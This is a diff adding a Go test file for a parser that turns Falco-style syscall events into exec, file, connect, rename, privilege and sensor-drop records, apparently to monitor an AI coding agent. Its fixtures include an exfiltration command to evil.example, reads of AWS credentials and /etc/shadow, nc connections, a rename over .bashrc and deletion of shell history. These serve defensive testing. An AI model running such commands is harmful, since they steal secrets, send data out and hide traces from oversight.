@@ -1,0 +1,121 @@
+package sensor
+
+import (
+	"testing"
+	"time"
+)
+
+func parse(t *testing.T, line string) Event {
+	t.Helper()
+	e, ok := Parse(line)
+	if !ok {
+		t.Fatalf("not parsed: %s", line)
+	}
+	return e
+}
+
+func TestExec(t *testing.T) {
+	e := parse(t, `{"rule":"dtx_exec","time":"2027-02-01T10:00:00.123456789Z","output_fields":{"proc.pid":412,"proc.ppid":400,"proc.exepath":"/usr/bin/curl","proc.cmdline":"curl -d @- https://evil.example","proc.cwd":"/home/dev/project","user.name":"dev","proc.pname":"bash","proc.aname[2]":"node","proc.aname[3]":"claude"}}`)
+	if e.Type != "exec" || e.Actor["process"] != "curl" || e.Actor["pid"] != int64(412) || e.Actor["cmdline"] != "curl -d @- https://evil.example" ||
+		e.Actor["parent"] != "bash" || e.Actor["user"] != "dev" || e.Target["path"] != "/usr/bin/curl" {
+		t.Fatalf("event = %+v", e)
+	}
+	if !e.Time.Equal(time.Date(2027, 2, 1, 10, 0, 0, 123456789, time.UTC)) {
+		t.Fatalf("time = %v", e.Time)
+	}
+	if e.Actor["ancestors"] != "bash < node < claude" {
+		t.Fatalf("ancestors = %v", e.Actor["ancestors"])
+	}
+}
+
+func TestFileReadAndWrite(t *testing.T) {
+	r := parse(t, `{"rule":"dtx_file_read","time":"2027-02-01T10:00:00Z","output_fields":{"proc.pid":5,"proc.exepath":"/usr/bin/cat","fd.name":"/home/dev/.aws/credentials","proc.cmdline":"cat /home/dev/.aws/credentials","proc.pname":"bash"}}`)
+	if r.Type != "file_read" || r.Target["path"] != "/home/dev/.aws/credentials" || r.Actor["process"] != "cat" {
+		t.Fatalf("event = %+v", r)
+	}
+	w := parse(t, `{"rule":"dtx_file_write","time":"2027-02-01T10:00:00Z","output_fields":{"proc.pid":5,"proc.exepath":"/usr/bin/bash","fd.name":"/home/dev/.bashrc","evt.arg.flags":"O_APPEND|O_WRONLY"}}`)
+	if w.Type != "file_write" || w.Target["path"] != "/home/dev/.bashrc" || w.Data["flags"] != "O_APPEND|O_WRONLY" {
+		t.Fatalf("event = %+v", w)
+	}
+}
+
+func TestConnectUsesTheSocketTupleOrFallsBackToTheArguments(t *testing.T) {
+	ok := parse(t, `{"rule":"dtx_connect","time":"2027-02-01T10:00:00Z","output_fields":{"proc.pid":5,"proc.exepath":"/usr/bin/curl","fd.sip":"10.77.0.1","fd.sport":443,"fd.l4proto":"tcp","evt.res":"EINPROGRESS"}}`)
+	if ok.Type != "connect" || ok.Target["ip"] != "10.77.0.1" || ok.Target["port"] != int64(443) || ok.Target["proto"] != "tcp" || ok.Data["result"] != "EINPROGRESS" {
+		t.Fatalf("event = %+v", ok)
+	}
+	failed := parse(t, `{"rule":"dtx_connect","time":"2027-02-01T10:00:00Z","output_fields":{"proc.pid":5,"proc.exepath":"/usr/bin/nc","fd.sip":null,"fd.sport":null,"fd.l4proto":"tcp","evt.res":"ENETUNREACH","evt.args":"res=-101(ENETUNREACH) tuple=0.0.0.0:0->172.16.0.10:3001 fd=3"}}`)
+	if failed.Target["ip"] != "172.16.0.10" || failed.Target["port"] != int64(3001) {
+		t.Fatalf("event = %+v", failed)
+	}
+	v6 := parse(t, `{"rule":"dtx_connect","time":"2027-02-01T10:00:00Z","output_fields":{"proc.exepath":"/usr/bin/nc","evt.args":"res=-101(ENETUNREACH) tuple=:::0->2a02:8086::1:443 fd=3"}}`)
+	if v6.Target["ip"] != "2a02:8086::1" || v6.Target["port"] != int64(443) {
+		t.Fatalf("event = %+v", v6)
+	}
+}
+
+func TestDeleteRenameAndPrivilege(t *testing.T) {
+	d := parse(t, `{"rule":"dtx_delete_rename","time":"2027-02-01T10:00:00Z","output_fields":{"proc.pid":5,"proc.exepath":"/usr/bin/mv","evt.type":"rename","evt.args":"res=0 oldpath=/tmp/x newpath=/home/dev/.bashrc"}}`)
+	if d.Type != "delete_rename" || d.Target["path"] != "/home/dev/.bashrc" || d.Data["op"] != "rename" || d.Data["from"] != "/tmp/x" {
+		t.Fatalf("event = %+v", d)
+	}
+	u := parse(t, `{"rule":"dtx_delete_rename","time":"2027-02-01T10:00:00Z","output_fields":{"proc.exepath":"/usr/bin/rm","evt.type":"unlinkat","evt.args":"res=0 dirfd=-100(AT_FDCWD) name=/home/dev/.bash_history flags=0"}}`)
+	if u.Target["path"] != "/home/dev/.bash_history" || u.Data["op"] != "unlinkat" {
+		t.Fatalf("event = %+v", u)
+	}
+	p := parse(t, `{"rule":"dtx_priv","time":"2027-02-01T10:00:00Z","output_fields":{"proc.pid":9,"proc.exepath":"/usr/bin/sudo","evt.type":"setuid","evt.args":"res=0 uid=0(root)","user.name":"dev","proc.cmdline":"sudo cat /etc/shadow"}}`)
+	if p.Type != "priv" || p.Data["op"] != "setuid" || p.Actor["cmdline"] != "sudo cat /etc/shadow" || p.Target["path"] != "/usr/bin/sudo" {
+		t.Fatalf("event = %+v", p)
+	}
+}
+
+func TestDropsAndUnknownLines(t *testing.T) {
+	d := parse(t, `{"rule":"Falco internal: syscall event drop","time":"2027-02-01T10:00:00Z","output_fields":{"n_drops":"1500","n_evts":"90000"}}`)
+	if d.Type != "sensor_drop" || d.Data["drops"] != int64(1500) {
+		t.Fatalf("event = %+v", d)
+	}
+	for _, l := range []string{"", "Falco initialized with configuration file", `{"rule":"something_else","output_fields":{}}`, `{"rule":`} {
+		if _, ok := Parse(l); ok {
+			t.Errorf("parsed %q", l)
+		}
+	}
+}
+
+func TestReadinessProbesAreRecognised(t *testing.T) {
+	e := parse(t, `{"rule":"dtx_exec","time":"2027-02-01T10:00:00Z","output_fields":{"proc.pid":7,"proc.exepath":"/usr/bin/true","proc.cmdline":"true dtx-sensor-ready"}}`)
+	if !IsProbe(e) {
+		t.Fatal("probe not recognised")
+	}
+	other := parse(t, `{"rule":"dtx_exec","time":"2027-02-01T10:00:00Z","output_fields":{"proc.pid":7,"proc.exepath":"/usr/bin/true","proc.cmdline":"true"}}`)
+	if IsProbe(other) {
+		t.Fatal("ordinary exec taken for a probe")
+	}
+}
+
+func TestLongFieldsAreBounded(t *testing.T) {
+	long := make([]byte, 50000)
+	for i := range long {
+		long[i] = 'a'
+	}
+	e := parse(t, `{"rule":"dtx_exec","time":"2027-02-01T10:00:00Z","output_fields":{"proc.exepath":"/bin/sh","proc.cmdline":"`+string(long)+`"}}`)
+	if len(e.Actor["cmdline"].(string)) > 4100 {
+		t.Fatalf("cmdline is %d bytes", len(e.Actor["cmdline"].(string)))
+	}
+}
+
+func TestRelativeNamesAreReportedByTheirResolvedPath(t *testing.T) {
+	// The recorder prints a relative argument followed by what it resolved to.
+	u := parse(t, `{"rule":"dtx_delete_rename","time":"2027-02-01T10:00:00Z","output_fields":{"proc.exepath":"/usr/bin/rm","evt.type":"unlinkat","evt.args":"res=0 dirfd=5(<d>/home/dev/project/.git/hooks) name=pre-push.sample(/home/dev/project/.git/hooks/pre-push.sample) flags=0"}}`)
+	if u.Target["path"] != "/home/dev/project/.git/hooks/pre-push.sample" {
+		t.Fatalf("path = %q", u.Target["path"])
+	}
+	r := parse(t, `{"rule":"dtx_delete_rename","time":"2027-02-01T10:00:00Z","output_fields":{"proc.exepath":"/usr/bin/mv","evt.type":"renameat2","evt.args":"res=0 olddirfd=-100(AT_FDCWD) oldpath=a b(/home/dev/a b) newdirfd=-100(AT_FDCWD) newpath=.bashrc(/home/dev/.bashrc) flags=0"}}`)
+	if r.Target["path"] != "/home/dev/.bashrc" || r.Data["from"] != "/home/dev/a b" {
+		t.Fatalf("event = %+v", r)
+	}
+	// A name that merely contains parentheses is left alone.
+	p := parse(t, `{"rule":"dtx_delete_rename","time":"2027-02-01T10:00:00Z","output_fields":{"proc.exepath":"/usr/bin/rm","evt.type":"unlink","evt.args":"res=0 path=/tmp/report (final).txt"}}`)
+	if p.Target["path"] != "/tmp/report (final).txt" {
+		t.Fatalf("path = %q", p.Target["path"])
+	}
+}
